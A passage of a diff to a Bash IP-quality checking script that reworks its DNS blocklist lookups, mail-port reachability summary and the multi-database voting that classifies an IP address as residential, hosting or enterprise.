+            if [[ -n "$sfs" ]] && jq -e 'type == "object" and .success == 1 and (.ip | type == "object") and (.ip.appears != null)' <<<"$sfs" >/dev/null 2>&1; then
                 app=$(jq -r '.ip.appears // 0' <<<"$sfs" 2>/dev/null || echo "0")
                 freq=$(jq -r '.ip.frequency // 0' <<<"$sfs" 2>/dev/null || echo "0")
                 echo "${app}|${freq}" >"$dir/web_sfs"
             fi
         ) &
 
-        # 3d. Spamhaus Direct Authoritative NS Query (bypasses 8.8.8.8/1.1.1.1 open-resolver block) + RFC 5782 DNSBLs
+        # 3d. Spamhaus Direct Authoritative NS Query (with safe local-resolver fallback) + RFC 5782 DNSBLs
         if command -v dig >/dev/null 2>&1; then
+            local tc_re='flags:[^;]*[[:space:]]tc([[:space:];]|$)'
             (
-                local sh_ans
-                sh_ans=$(dig +short +time=2 +tries=1 @a.gns.spamhaus.org "${rev_ip}.zen.spamhaus.org" A 2>/dev/null | grep -E '^127\.0\.0\.' | tr '\n' ',' | sed 's/,$//' || true)
-                if [[ -z "$sh_ans" ]]; then
-                    echo "clean|" >"$dir/web_spamhaus"
-                    echo "clean|zen.spamhaus.org" >"$dir/bl_zen.spamhaus.org"
-                else
-                    local -a tags=()
-                    local is_sbl_xbl=0
-                    [[ "$sh_ans" == *"127.0.0.2"* ]] && { tags+=("SBL"); is_sbl_xbl=1; }
-                    [[ "$sh_ans" == *"127.0.0.3"* ]] && { tags+=("CSS"); is_sbl_xbl=1; }
-                    [[ "$sh_ans" =~ 127\.0\.0\.[4-7] ]] && { tags+=("XBL"); is_sbl_xbl=1; }
-                    [[ "$sh_ans" =~ 127\.0\.0\.1[01] ]] && tags+=("PBL")
-                    local tag_str
-                    tag_str=$(IFS='+'; echo "${tags[*]}")
-                    if [[ $is_sbl_xbl -eq 1 ]]; then
-                        echo "listed|${tag_str:-ZEN}" >"$dir/web_spamhaus"
-                        echo "listed|zen.spamhaus.org" >"$dir/bl_zen.spamhaus.org"
-                    else
-                        echo "pbl|${tag_str:-PBL}" >"$dir/web_spamhaus"
-                        echo "marked|zen.spamhaus.org" >"$dir/bl_zen.spamhaus.org"
-                    fi
+                local sh_raw sh_verdict sh_st sh_tag
+                sh_raw=$(dig +noall +comments +answer +time=2 +tries=1 @a.gns.spamhaus.org "${rev_ip}.zen.spamhaus.org" A 2>/dev/null || true)
+                if [[ "$sh_raw" =~ $tc_re ]]; then
+                    sh_raw=$(dig +tcp +noall +comments +answer +time=2 +tries=1 @a.gns.spamhaus.org "${rev_ip}.zen.spamhaus.org" A 2>/dev/null || true)
                 fi
+                sh_verdict=$(classify_dnsbl_dig_output "zen.spamhaus.org" "$sh_raw")
+                if [[ "$sh_verdict" == "skip|"* ]]; then
+                    sh_raw=$(dig +noall +comments +answer +time=2 +tries=1 "${rev_ip}.zen.spamhaus.org" A 2>/dev/null || true)
+                    if [[ "$sh_raw" =~ $tc_re ]]; then
+                        sh_raw=$(dig +tcp +noall +comments +answer +time=2 +tries=1 "${rev_ip}.zen.spamhaus.org" A 2>/dev/null || true)
+                    fi
+                    sh_verdict=$(classify_dnsbl_dig_output "zen.spamhaus.org" "$sh_raw")
+                fi
+                IFS='|' read -r sh_st sh_tag <<<"$sh_verdict"
+                case "$sh_st" in
+                    clean)
+                        echo "clean|" >"$dir/web_spamhaus"
+                        echo "clean|zen.spamhaus.org" >"$dir/bl_zen.spamhaus.org" ;;
+                    listed)
+                        echo "listed|${sh_tag:-ZEN}" >"$dir/web_spamhaus"
+                        echo "listed|zen.spamhaus.org" >"$dir/bl_zen.spamhaus.org" ;;
+                    marked)
+                        echo "pbl|${sh_tag:-PBL}" >"$dir/web_spamhaus"
+                        echo "marked|zen.spamhaus.org" >"$dir/bl_zen.spamhaus.org" ;;
+                esac
             ) &
 
             local bl
@@ -12178,19 +16852,17 @@ probe_mail_and_dnsbl() {
                 bl="${bl// /}"
                 [[ -z "$bl" || "$bl" == "zen.spamhaus.org" ]] && continue
                 (
-                    local ans
-                    ans=$(dig +short +time=2 +tries=1 "${rev_ip}.${bl}" A 2>/dev/null | head -n 1)
-                    if [[ "$ans" =~ ^127\.255\.255\. ]]; then
-                        : # Open resolver query refused — omit from active count
-                    elif [[ -z "$ans" ]]; then
-                        echo "clean|$bl" >"$dir/bl_${bl}"
-                    elif [[ "$ans" == "127.0.0.2" ]]; then
-                        echo "listed|$bl" >"$dir/bl_${bl}"
-                    elif [[ "$ans" =~ ^127\. ]]; then
-                        echo "marked|$bl" >"$dir/bl_${bl}"
-                    else
-                        echo "clean|$bl" >"$dir/bl_${bl}"
+                    local raw_out verdict bst
+                    raw_out=$(dig +noall +comments +answer +time=2 +tries=1 "${rev_ip}.${bl}" A 2>/dev/null || true)
+                    if [[ "$raw_out" =~ $tc_re ]]; then
+                        raw_out=$(dig +tcp +noall +comments +answer +time=2 +tries=1 "${rev_ip}.${bl}" A 2>/dev/null || true)
                     fi
+                    verdict=$(classify_dnsbl_dig_output "$bl" "$raw_out")
+                    bst="${verdict%%|*}"
+                    case "$bst" in
+                        clean|marked|listed)
+                            echo "${bst}|${bl}" >"$dir/bl_${bl}" ;;
+                    esac
                 ) &
             done
         fi
@@ -12199,23 +16871,35 @@ probe_mail_and_dnsbl() {
 
     # Summarize overall Port 25 outbound status from MX handshake results
     if [[ ! -f "$dir/mail_local" ]]; then
-        local n_ok=0 n_rej=0 n_px=0 entry name st
+        local n_ok=0 n_rej=0 n_ban=0 n_px=0 n_blk=0 n_no6=0 n_dns=0 entry name st
         for entry in "${MAIL_PROVIDERS[@]}"; do
             name="${entry%%:*}"
             st=""
             [[ -f "$dir/smtp_$name" ]] && st=$(cat "$dir/smtp_$name")
             case "$st" in
-                ok)         ((n_ok++)) ;;
-                reject)     ((n_rej++)) ;;
-                proxy_deny) ((n_px++)) ;;
+                ok)         ((++n_ok)) ;;
+                reject)     ((++n_rej)) ;;
+                banner)     ((++n_ban)) ;;
+                proxy_deny) ((++n_px)) ;;
+                noipv6)     ((++n_no6)) ;;
+                dnserr)     ((++n_dns)) ;;
+                *)          ((++n_blk)) ;;
             esac
         done
         if ((n_ok > 0)); then
             echo "ok" >"$dir/mail_local"
         elif ((n_rej > 0)); then
             echo "reject" >"$dir/mail_local"
+        elif ((n_ban > 0)); then
+            echo "banner" >"$dir/mail_local"
         elif ((n_px > 0)) && [[ -n "$RAW_PROXY" ]]; then
             echo "proxy_deny" >"$dir/mail_local"
+        elif ((n_blk > 0)); then
+            echo "block" >"$dir/mail_local"
+        elif ((n_no6 > 0)); then
+            echo "noipv6" >"$dir/mail_local"
+        elif ((n_dns > 0)); then
+            echo "dnserr" >"$dir/mail_local"
         else
             echo "block" >"$dir/mail_local"
         fi
@@ -12224,6 +16908,48 @@ probe_mail_and_dnsbl() {
 
 # ==============================================================================
 # Score Bar Renderer (xykt/IPQuality Visual Style)
+
+# Pure multi-DB IP ownership classifier (returns: dual_isp | isp | single_isp_hosting | enterprise | hosting | unknown)
+# Requires positive attribution evidence; never defaults zero-data responses or pure Edu/Gov/Org networks to hosting.
+classify_ip_ownership() {
+    local res_u="${1:-0}" host_u="${2:-0}" ent_u="${3:-0}"
+    local com_isp="${4:-0}" com_host="${5:-0}" com_ent="${6:-0}"
+    local srv_y="${7:-0}" srv_n="${8:-0}" dual_pairs="${9:-0}"
+    local dual_isp="${10:-}" ippure_res="${11:-}" net_type="${12:-}" lease_matched="${13:-}" c_isp="${14:-0}"
+
+    local has_res_signal=0 has_host_signal=0 has_ent_signal=0 is_majority_host=0
+    if ((res_u > 0)) || [[ "$ippure_res" == "true" || "$net_type" == "consumer_isp_likely" ]]; then
+        has_res_signal=1
+    fi
+    if ((host_u > 0 || com_host > 0 || srv_y > 0)) || \
+       [[ "$ippure_res" == "false" || "$lease_matched" == "true" || "$dual_isp" == "single_isp_hosting" ]]; then
+        has_host_signal=1
+    fi
+    if ((ent_u > 0 || com_ent > 0)); then
+        has_ent_signal=1
+    fi
+    if ((host_u > res_u)) || \
+       ((host_u == res_u && host_u > 0 && com_host > com_isp)) || \
+       ((srv_y > 0 && srv_y >= srv_n && host_u >= 1)) || \
+       [[ "$lease_matched" == "true" && ( $host_u -ge 1 || $com_host -ge 1 || $srv_y -ge 1 ) ]]; then
+        is_majority_host=1
+    fi
+
+    if [[ "$lease_matched" != "true" && $is_majority_host -eq 0 ]] && ((com_isp > com_host)) && \
+       { [[ "$dual_isp" == "dual_isp" ]] || { [[ -z "$dual_isp" ]] && ((dual_pairs >= 2 || (dual_pairs >= 1 && res_u > host_u))); }; }; then
+        printf 'dual_isp\n'
+    elif [[ $has_res_signal -eq 1 && $is_majority_host -eq 0 ]] && ((res_u > host_u || srv_n > srv_y)); then
+        printf 'isp\n'
+    elif [[ "$dual_isp" == "single_isp_hosting" ]] || { [[ "$lease_matched" == "true" && "$c_isp" == "1" ]]; }; then
+        printf 'single_isp_hosting\n'
+    elif ((is_majority_host == 0 && has_host_signal == 0 && has_ent_signal == 1)); then
+        printf 'enterprise\n'
+    elif ((has_host_signal == 1 || is_majority_host == 1)); then
+        printf 'hosting\n'
+    else
+        printf 'unknown\n'
+    fi
+}
 
 inspect_ip() {
     local ip="$1" stack="$2" quiet_buf="${3:-0}"
@@ -12248,6 +16974,7 @@ inspect_ip() {
     probe_db_ipinfo "$stack" "$ip" "$dir/ipinfo" &
     probe_db_ipwhois "$stack" "$ip" "$dir/ipwhois" &
     probe_db_ipquery "$ip" "$dir/ipquery" &
+    probe_db_proxycheck "$stack" "$ip" "$dir/proxycheck" &
     probe_db_ipapi_com "$ip" "$dir/ipapicom" &
     probe_authoritative_rir "$ip" "$dir/pfxhist" &
 
@@ -12285,7 +17012,13 @@ inspect_ip() {
     local suite
     suite=$(resolve_region_suite "$cc_primary")
 
-    local ptr
+    local ptr ptr_db_ok=0
+    if [[ "$(kv_get "$dir/ipforai" "ptr_checked")" == "1" || \
+          "$(kv_get "$dir/iplark" "ptr_checked")" == "1" || \
+          "$(kv_get "$dir/ipregistry" "ptr_checked")" == "1" || \
+          "$(kv_get "$dir/ipapicom" "ptr_checked")" == "1" ]]; then
+        ptr_db_ok=1
+    fi
     ptr=$(kv_get "$dir/ipforai" "ptr")
     [[ -z "$ptr" ]] && ptr=$(kv_get "$dir/iplark" "ptr")
     [[ -z "$ptr" ]] && ptr=$(kv_get "$dir/ipregistry" "ptr")
@@ -12295,7 +17028,7 @@ inspect_ip() {
     local mail_pid=""
     if [[ $SKIP_MAIL -eq 0 ]]; then
         ((quiet_buf == 0)) && start_spinner "$ip_disp" "${L[prog_mail]}" 78
-        probe_mail_and_dnsbl "$stack" "$ip" "$ptr" "$dir" &
+        probe_mail_and_dnsbl "$stack" "$ip" "$ptr" "$dir" "$ptr_db_ok" &
         mail_pid=$!
     fi
 
@@ -12312,7 +17045,7 @@ inspect_ip() {
     ((quiet_buf == 0)) && stop_spinner
 
     # ---------------- Aggregate Basic Info ----------------
-    local asn org lat lon post tz cc reg_cc city_str country_name reg_name dms map_url
+    local asn="" org="" lat="" lon="" post="" tz="" cc="" reg_cc="" city_str="" country_name="" reg_name="" dms="" map_url=""
     local geo_c1 geo_c2 geo_r1 geo_r2 geo_co
     geo_c1=$(kv_get "$dir/ipforai" "city_en")
     geo_c2=$(kv_get "$dir/ippure" "city")
@@ -12350,8 +17083,12 @@ inspect_ip() {
     asn=$(kv_get "$dir/pfxhist" "auth_asn")
     [[ -z "$asn" ]] && asn=$(kv_get "$dir/ipforai" "asn")
     [[ -z "$asn" ]] && asn=$(kv_get "$dir/ippure" "asn")
+    asn="${asn#[Aa][Ss]}"
+    [[ "$asn" =~ ^[0-9]+$ ]] || asn=""
+    local asn_unassigned=0
+    [[ "$(kv_get "$dir/pfxhist" "asn_unassigned")" == "1" ]] && asn_unassigned=1
     org=""
-    local rdap_as_org ripe_as_org org_cand
+    local rdap_as_org ripe_as_org org_cand org_clean
     rdap_as_org=$(kv_get "$dir/pfxhist" "rdap_as_org")
     ripe_as_org=$(kv_get "$dir/pfxhist" "ripe_as_org")
     for org_cand in \
@@ -12360,25 +17097,30 @@ inspect_ip() {
         "$(kv_get "$dir/ipforai" "as_org")" \
         "$(kv_get "$dir/ippure" "org")" \
         "$(kv_get "$dir/ipforai" "org")"; do
-        if ! is_bad_org_name "$org_cand"; then
-            org="$org_cand"
+        org_clean="$org_cand"
+        if [[ $FULL_IP -eq 0 && -n "$org_clean" ]]; then
+            org_clean=$(printf '%s' "$org_clean" | sed -E 's/[[:space:]]*\([A-Za-z0-9]+(-[A-Za-z0-9]+)+\)[[:space:]]*$//')
+            org_clean=$(mask_inline_ips "$org_clean")
+        fi
+        if ! is_bad_org_name "$org_clean"; then
+            org="$org_clean"
             break
         fi
     done
 
     cc="$cc_primary"
-    local rir_cc rdap_cc w_cc sub_reg_cc reg_disp=""
+    local rir_cc rdap_cc w_cc sub_reg_cc fb_reg_cc reg_disp=""
     rir_cc=$(kv_get "$dir/pfxhist" "rir_cc")
     rdap_cc=$(kv_get "$dir/pfxhist" "rdap_cc")
     w_cc=$(kv_get "$dir/pfxhist" "w_cc")
+    fb_reg_cc=$(kv_get "$dir/ipforai" "reg_cc")
+    [[ "$rir_cc" =~ ^(EU|ZZ|XX|AP)$ ]] && rir_cc=""
+    [[ "$rdap_cc" =~ ^(EU|ZZ|XX|AP)$ ]] && rdap_cc=""
+    [[ "$w_cc" =~ ^(EU|ZZ|XX|AP)$ ]] && w_cc=""
+    [[ "$fb_reg_cc" =~ ^(EU|ZZ|XX|AP)$ ]] && fb_reg_cc=""
     sub_reg_cc="${rdap_cc:-$w_cc}"
-    [[ "$sub_reg_cc" == "EU" || "$sub_reg_cc" == "ZZ" ]] && sub_reg_cc=""
-    if [[ "$rir_cc" == "EU" || "$rir_cc" == "ZZ" ]]; then
-        rir_cc="$sub_reg_cc"
-    fi
-    reg_cc="${rir_cc:-$sub_reg_cc}"
-    [[ -z "$reg_cc" ]] && reg_cc=$(kv_get "$dir/ipforai" "reg_cc")
-    [[ -z "$reg_cc" ]] && reg_cc="$cc"
+    reg_cc="${rir_cc:-${sub_reg_cc:-$fb_reg_cc}}"
+    local eff_reg_cc="${sub_reg_cc:-${rir_cc:-$fb_reg_cc}}"
 
     local region_disp="" city_disp="" geo_tuple=""
     geo_tuple=$(
@@ -12418,16 +17160,16 @@ inspect_ip() {
         [[ "${ai_cc_chk^^}" == "${cc^^}" ]] && country_name=$(kv_get "$dir/ipforai" "country_en")
         [[ -z "$country_name" && -n "$cc" ]] && country_name=$(iso2_to_display_name "$cc")
     fi
-    [[ -n "$reg_cc" ]] && reg_name=$(iso2_to_display_name "$reg_cc")
-    if [[ -n "$reg_cc" ]]; then
-        reg_disp="[${reg_cc}]${reg_name}"
+    [[ -n "$eff_reg_cc" ]] && reg_name=$(iso2_to_display_name "$eff_reg_cc")
+    if [[ -n "$eff_reg_cc" ]]; then
+        reg_disp="[${eff_reg_cc}]${reg_name}"
         if [[ -n "$rir_cc" && -n "$sub_reg_cc" && "$rir_cc" != "$sub_reg_cc" ]]; then
-            local sub_reg_name
-            sub_reg_name=$(iso2_to_display_name "$sub_reg_cc")
+            local parent_reg_name
+            parent_reg_name=$(iso2_to_display_name "$rir_cc")
             if [[ "$LANG_CODE" == "cn" ]]; then
-                reg_disp="[${rir_cc}]${reg_name} (子网:[${sub_reg_cc}]${sub_reg_name})"
+                reg_disp="[${sub_reg_cc}]${reg_name} (父网:[${rir_cc}]${parent_reg_name})"
             else
-                reg_disp="[${rir_cc}]${reg_name} (Sub:[${sub_reg_cc}]${sub_reg_name})"
+                reg_disp="[${sub_reg_cc}]${reg_name} (Parent:[${rir_cc}]${parent_reg_name})"
             fi
         fi
     fi
@@ -12455,7 +17197,7 @@ inspect_ip() {
     if [[ -z "$gem_loc" && -f "$dir/m_youtube" ]]; then
         local yt_st="" yt_cc=""
         IFS='|' read -r yt_st yt_cc _ _ <"$dir/m_youtube"
-        if [[ "$yt_st" == "cn" || -n "$yt_cc" ]]; then
+        if [[ "$yt_st" =~ ^(yes|noprem|cn|captcha)$ ]] && [[ "$yt_st" == "cn" || -n "$yt_cc" ]]; then
             gem_cc="${yt_cc:-CN}"
             gem_loc="$(LANG_CODE="en" iso2_to_display_name "$gem_cc") (YouTube)"
         fi
@@ -12473,9 +17215,9 @@ inspect_ip() {
         fi
     fi
 
-    # Native vs Broadcast (Strictly authoritative 5-RIR delegation/RDAP/WHOIS + active BGP Anycast table;
-    # zero reliance on third-party broadcast flags such as IPPure or IPForAI)
-    local auth_status_chk bgp_anycast actual_geo_cc is_native=1
+    # Native vs Broadcast vs Unverified (Strictly authoritative 5-RIR delegation/RDAP/WHOIS + active BGP Anycast table;
+    # never fabricates Native IP when RIR/WHOIS registration country or GeoIP consensus is unavailable)
+    local auth_status_chk bgp_anycast actual_geo_cc is_native=-1
     auth_status_chk="$(kv_get "$dir/pfxhist" "rdap_type") $(kv_get "$dir/pfxhist" "w_status") $(kv_get "$dir/pfxhist" "rdap_name") $(kv_get "$dir/pfxhist" "w_netname")"
     bgp_anycast=$(kv_get "$dir/pfxhist" "bgp_anycast")
     actual_geo_cc=$(resolve_consensus_geo_cc "$cc" \
@@ -12485,7 +17227,7 @@ inspect_ip() {
         "$(kv_get "$dir/ipwhois" "cc")" \
         "$(kv_get "$dir/ipapicom" "cc")" \
         "$(kv_get "$dir/ipquery" "cc")")
-    is_native=$(resolve_is_native_ip "$actual_geo_cc" "$rir_cc" "$sub_reg_cc" "$auth_status_chk" "${bgp_anycast:-0}")
+    is_native=$(resolve_is_native_ip "$actual_geo_cc" "$rir_cc" "$sub_reg_cc" "$auth_status_chk" "${bgp_anycast:-0}" "$fb_reg_cc")
 
     local dual_isp ippure_res net_type
     dual_isp=$(kv_get "$dir/ipforai" "dual_isp")
@@ -12493,15 +17235,28 @@ inspect_ip() {
     net_type=$(kv_get "$dir/ipforai" "net_type")
 
     # Pre-extract multi-DB usage/company types & server risk flags for cross-validated ownership voting
-    local u_ippure u_ipforai u_ipreg raw_px_usage u_px u_ipinfo u_ipapi
+    local ai_px_avail ai_px_num ai_px_type ai_threat ai_ab_hit ai_acc_raw
+    local ai_proxy="" ai_tor="" ai_vpn="" ai_srv="" ai_abuse="" ai_bot=""
+    ai_px_avail=$(kv_get "$dir/ipforai" "px_avail")
+    ai_px_num=$(kv_get "$dir/ipforai" "px_is_proxy")
+    ai_px_type=$(kv_get "$dir/ipforai" "px_type")
+    ai_threat=$(kv_get "$dir/ipforai" "px_threat")
+    ai_ab_hit=$(kv_get "$dir/ipforai" "ab_hit")
+    ai_acc_raw=$(kv_get "$dir/ipforai" "access_type")
+
+    local u_ippure u_ipforai u_ipreg raw_px_usage u_ipinfo u_ipapi
     u_ippure=$(kv_get "$dir/ippure" "utype")
-    u_ipforai=$(kv_get "$dir/ipforai" "access_type")
+    u_ipforai="$ai_acc_raw"
     [[ -z "$u_ipforai" || "$u_ipforai" == "unknown" ]] && u_ipforai=$(kv_get "$dir/ipforai" "net_type")
     [[ "$net_type" == *"_proxy"* ]] && u_ipforai="$net_type"
     u_ipreg=$(kv_get "$dir/ipregistry" "utype")
     raw_px_usage=$(kv_get "$dir/ipforai" "px_usage")
-    u_px="$raw_px_usage"
-    [[ -z "$u_px" ]] && u_px=$(kv_get "$dir/ipforai" "as_cat")
+    if [[ "$ai_px_avail" == "false" ]]; then
+        raw_px_usage=""
+        ai_px_num=""
+        ai_px_type=""
+        ai_threat=""
+    fi
     u_ipinfo=$(kv_get "$dir/ipinfo" "utype")
     u_ipapi=$(kv_get "$dir/ipapicom" "utype")
 
@@ -12511,22 +17266,60 @@ inspect_ip() {
     c_ipinfo=$(kv_get "$dir/ipinfo" "ctype")
     c_ipq=$(kv_get "$dir/ipquery" "ctype")
 
-    local ai_px_num ai_px_type ai_threat ai_proxy="false" ai_tor="false" ai_vpn="false" ai_srv="false" ai_abuse="false" ai_bot="false"
-    ai_px_num=$(kv_get "$dir/ipforai" "px_is_proxy")
-    ai_px_type=$(kv_get "$dir/ipforai" "px_type")
-    ai_threat=$(kv_get "$dir/ipforai" "px_threat")
-    if [[ -z "$(kv_get "$dir/ipforai" "cc")" ]]; then
-        ai_proxy=""; ai_tor=""; ai_vpn=""; ai_srv=""; ai_abuse=""; ai_bot=""
-    else
-        [[ "$ai_px_num" != "0" && -n "$ai_px_num" ]] && ai_proxy="true"
-        [[ "$ai_px_type" == "TOR" || "$net_type" == "tor_exit" ]] && ai_tor="true"
-        [[ "$ai_px_type" == "VPN" || "$net_type" == "vpn_proxy" ]] && ai_vpn="true"
-        [[ "$ai_px_type" == "DCH" || "$u_ipforai" == "datacenter"* || "$u_ipforai" == "public_cloud" ]] && ai_srv="true"
-        [[ -n "$ai_threat" && "$ai_threat" != "-" ]] && ai_abuse="true"
-        [[ "$ai_px_type" == "SES" || "$net_type" == *"crawler"* ]] && ai_bot="true"
+    local eff_px_usage="$raw_px_usage"
+
+    local has_px_bool=0 has_px_type=0 has_px_usage=0 has_net_ev=0 has_acc_ev=0 has_acc_nonpx=0
+    [[ "${ai_px_num,,}" =~ ^(0|1|true|false)$ ]] && has_px_bool=1
+    if [[ -n "$ai_px_type" ]] && ! [[ "${ai_px_type,,}" =~ ^(unknown|null|-|none|n/a|na)$ ]]; then
+        has_px_type=1
+    fi
+    if [[ -n "$eff_px_usage" ]] && ! [[ "${eff_px_usage,,}" =~ ^(unknown|null|-|none|n/a|na)$ ]]; then
+        has_px_usage=1
+    fi
+    if [[ "$ai_px_type" == "-" ]] && ((has_px_bool == 1 && has_px_usage == 1)); then
+        has_px_type=1
+    fi
+    [[ -n "$net_type" && "${net_type,,}" != "unknown" ]] && has_net_ev=1
+    [[ -n "$ai_acc_raw" && "${ai_acc_raw,,}" != "unknown" ]] && has_acc_ev=1
+    [[ $has_acc_ev -eq 1 && "$ai_acc_raw" != *"proxy"* ]] && has_acc_nonpx=1
+
+    if [[ "${ai_px_num,,}" == "true" || "$ai_px_num" == "1" || "$net_type" == *"_proxy"* || "$ai_acc_raw" == "proxy_network" ]]; then
+        ai_proxy="true"
+    elif ((has_px_bool == 1 || has_net_ev == 1 || has_acc_ev == 1)); then
+        ai_proxy="false"
     fi
 
-    local res_use_votes=0 host_use_votes=0 com_isp_votes=0 com_host_votes=0 srv_yes_votes=0 srv_no_votes=0 u_tok c_tok s_tok
+    if [[ "$ai_px_type" == "TOR" || "$net_type" == "tor_exit" ]]; then
+        ai_tor="true"
+    elif ((has_px_type == 1 || has_net_ev == 1)); then
+        ai_tor="false"
+    fi
+
+    if [[ "$ai_px_type" == "VPN" || "$net_type" == "vpn_proxy" ]]; then
+        ai_vpn="true"
+    elif ((has_px_type == 1 || has_net_ev == 1)); then
+        ai_vpn="false"
+    fi
+
+    if [[ "$ai_px_type" == "DCH" || "${eff_px_usage^^}" == "DCH" || "$u_ipforai" == "datacenter"* || "$u_ipforai" == "public_cloud" || "$net_type" == "datacenter"* || "$net_type" == "public_cloud" ]]; then
+        ai_srv="true"
+    elif ((has_px_type == 1 || has_px_usage == 1 || has_net_ev == 1 || has_acc_nonpx == 1)); then
+        ai_srv="false"
+    fi
+
+    if [[ "$ai_ab_hit" == "true" ]] || { [[ "$ai_px_avail" != "false" && -n "$ai_threat" ]] && ! [[ "${ai_threat,,}" =~ ^(-|none|null|false|0|clean|low|unknown|n/a|na|unspecified|undetermined)$ ]]; }; then
+        ai_abuse="true"
+    elif [[ "$ai_ab_hit" == "false" ]] || { [[ "$ai_px_avail" != "false" && "${ai_threat,,}" =~ ^(-|none|clean|false|0)$ ]] && ((has_px_bool == 1 || has_px_usage == 1)); }; then
+        ai_abuse="false"
+    fi
+
+    if [[ "$ai_px_type" == "SES" || "${eff_px_usage^^}" == "SES" || "$net_type" == *"crawler"* || "$net_type" == *"bot"* ]]; then
+        ai_bot="true"
+    elif ((has_px_type == 1 || has_net_ev == 1)); then
+        ai_bot="false"
+    fi
+
+    local res_use_votes=0 host_use_votes=0 ent_use_votes=0 com_isp_votes=0 com_host_votes=0 com_ent_votes=0 srv_yes_votes=0 srv_no_votes=0 u_tok c_tok s_tok
     _is_isp_type() {
         case "${1,,}" in
             isp|residential|lineisp|consumer*|fixed_broadband|isp_network|mobile|wireless|mob|cellular|mobile_carrier) return 0 ;;
@@ -12539,23 +17332,34 @@ inspect_ip() {
             *) return 1 ;;
         esac
     }
+    _is_ent_type() {
+        case "${1,,}" in
+            business|com|commercial|corporate|business_broadband|enterprise|education|edu|educational|government|gov|banking|organization|org|nonprofit) return 0 ;;
+            *) return 1 ;;
+        esac
+    }
     for u_tok in "$u_ippure" "$u_ipforai" "$u_ipreg" "$raw_px_usage" "$u_ipinfo" "$u_ipapi"; do
         if _is_isp_type "$u_tok"; then
-            ((res_use_votes++))
+            ((++res_use_votes))
         elif _is_host_type "$u_tok"; then
-            ((host_use_votes++))
+            ((++host_use_votes))
+        elif _is_ent_type "$u_tok"; then
+            ((++ent_use_votes))
         fi
     done
-    for c_tok in "$u_ippure" "$c_ipforai" "$c_ipreg" "$c_ipforai" "$c_ipinfo" "$c_ipq"; do
+    for c_tok in "$c_ipforai" "$c_ipreg" "$c_ipinfo" "$c_ipq"; do
         if _is_isp_type "$c_tok"; then
-            ((com_isp_votes++))
+            ((++com_isp_votes))
         elif _is_host_type "$c_tok"; then
-            ((com_host_votes++))
+            ((++com_host_votes))
+        elif _is_ent_type "$c_tok"; then
+            ((++com_ent_votes))
         fi
     done
-    local dual_pair_hits=0
-    _is_isp_type "$u_ipinfo" && _is_isp_type "$c_ipinfo" && ((dual_pair_hits++))
-    _is_isp_type "$u_ipreg" && _is_isp_type "$c_ipreg" && ((dual_pair_hits++))
+    local dual_pair_hits=0 c_ipforai_is_isp=0
+    _is_isp_type "$u_ipinfo" && _is_isp_type "$c_ipinfo" && ((++dual_pair_hits))
+    _is_isp_type "$u_ipreg" && _is_isp_type "$c_ipreg" && ((++dual_pair_hits))
+    _is_isp_type "$c_ipforai" && c_ipforai_is_isp=1
 
     for s_tok in \
         "$ai_srv" \
@@ -12566,9 +17370,9 @@ inspect_ip() {
         "$(kv_get "$dir/ipquery" "srv")" \
         "$(kv_get "$dir/ipapicom" "srv")"; do
         if [[ "$s_tok" == "true" ]]; then
-            ((srv_yes_votes++))
+            ((++srv_yes_votes))
         elif [[ "$s_tok" == "false" ]]; then
-            ((srv_no_votes++))
+            ((++srv_no_votes))
         fi
     done
 
@@ -12625,31 +17429,24 @@ inspect_ip() {
         lease_pfx="$auth_lease_pfx"
     else
         lease_matched=$(kv_get "$dir/ipforai" "lease_matched")
-        lease_name=$(kv_get "$dir/ipforai" "lease_name")
-        lease_mnt=$(kv_get "$dir/ipforai" "lease_mnt")
-        lease_pfx=$(kv_get "$dir/ipforai" "lease_pfx")
+        if [[ "$lease_matched" == "true" ]]; then
+            lease_name=$(kv_get "$dir/ipforai" "lease_name")
+            lease_mnt=$(kv_get "$dir/ipforai" "lease_mnt")
+            lease_pfx=$(kv_get "$dir/ipforai" "lease_pfx")
+        else
+            lease_matched="false"
+            lease_name=""
+            lease_mnt=""
+            lease_pfx=""
+        fi
     fi
 
-    local has_res_signal=0 is_majority_host=0 ownership_attr="hosting"
-    if ((res_use_votes > 0)) || [[ "$ippure_res" == "true" || "$net_type" == "consumer_isp_likely" ]]; then
-        has_res_signal=1
-    fi
-    if ((host_use_votes > res_use_votes)) || \
-       ((host_use_votes == res_use_votes && host_use_votes > 0 && com_host_votes > com_isp_votes)) || \
-       ((srv_yes_votes > 0 && srv_yes_votes >= srv_no_votes && host_use_votes >= 1)) || \
-       [[ "$lease_matched" == "true" && ( $host_use_votes -ge 1 || $com_host_votes -ge 1 || $srv_yes_votes -ge 1 ) ]]; then
-        is_majority_host=1
-    fi
-    if [[ "$lease_matched" != "true" && $is_majority_host -eq 0 ]] && ((com_isp_votes > com_host_votes)) && \
-       { [[ "$dual_isp" == "dual_isp" ]] || { [[ -z "$dual_isp" ]] && ((dual_pair_hits >= 2 || (dual_pair_hits >= 1 && res_use_votes > host_use_votes))); }; }; then
-        ownership_attr="dual_isp"
-    elif [[ $has_res_signal -eq 1 && $is_majority_host -eq 0 ]] && ((res_use_votes > host_use_votes || srv_no_votes > srv_yes_votes)); then
-        ownership_attr="isp"
-    elif [[ "$dual_isp" == "single_isp_hosting" ]] || { [[ "$lease_matched" == "true" ]] && _is_isp_type "$c_ipforai"; }; then
-        ownership_attr="single_isp_hosting"
-    else
-        ownership_attr="hosting"
-    fi
+    local ownership_attr
+    ownership_attr=$(classify_ip_ownership \
+        "$res_use_votes" "$host_use_votes" "$ent_use_votes" \
+        "$com_isp_votes" "$com_host_votes" "$com_ent_votes" \
+        "$srv_yes_votes" "$srv_no_votes" "$dual_pair_hits" \
+        "$dual_isp" "$ippure_res" "$net_type" "$lease_matched" "$c_ipforai_is_isp")
 
     local shared_mnt_org=""
     if [[ -n "$rdap_as_org" && -n "$rdap_ip_mnts" && -n "$rdap_as_mnts" ]]; then
@@ -12667,16 +17464,18 @@ inspect_ip() {
     local l2_pfx_raw="${rdap_pfx:-${w_pfx:-${auth_lease_pfx:-${bgp_pfx:-${sub_pfx:-$lease_pfx}}}}}"
     local l2_pfx
     l2_pfx=$(mask_prefix "$l2_pfx_raw")
-    local l2_org="" l2_cand
+    local l2_org="" l2_cand l2_clean
     for l2_cand in "$rdap_org_strict" "$w_org_strict" "$w_descr" "$shared_mnt_org" "$rdap_org_admin" "$irr_descr" "$sub_org"; do
-        if ! is_bad_org_name "$l2_cand"; then
-            l2_org="$l2_cand"
+        l2_clean="$l2_cand"
+        if [[ $FULL_IP -eq 0 && -n "$l2_clean" ]]; then
